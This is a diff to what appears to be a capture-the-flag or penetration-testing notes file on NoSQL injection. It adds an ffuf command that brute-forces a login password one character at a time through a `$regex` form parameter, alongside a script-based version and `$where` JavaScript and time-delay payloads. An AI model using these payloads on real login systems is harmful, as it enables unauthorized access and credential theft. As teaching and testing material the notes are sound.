@@ -22,6 +22,9 @@ Extract a field char by char with `$regex` (same idea as [oracles](../02-info-le
 `python scripts/leak/prefix_oracle.py $T/login --post 'username=admin&password[$regex]=^{}' --true-text Welcome --charset alnum`
 (form body; the app must accept `x[$op]=` form syntax. Regex chars `{ } . * +` in a guess need `\`
 escaping, so use `--charset alnum` and add the `flag{`-style characters by hand.)
+Standard tool, ffuf one char per round (add the hit after `^`, run again; `cs.txt` = `printf '%s\n' {a..z} {A..Z} {0..9} > cs.txt`):
+`ffuf -u $T/login -d 'username=admin&password[$regex]=^FUZZ' -H 'Content-Type: application/x-www-form-urlencoded' -w cs.txt -mr Welcome`
+(more: [oracles → standard tools](../02-info-leak/oracles.md#exploit-with-standard-tools)).
 `$where` (server-side JS): `{"$where":"this.password.match(/^f/)"}` or `'; sleep(3000); '` for time.
 
 ## Why it happens
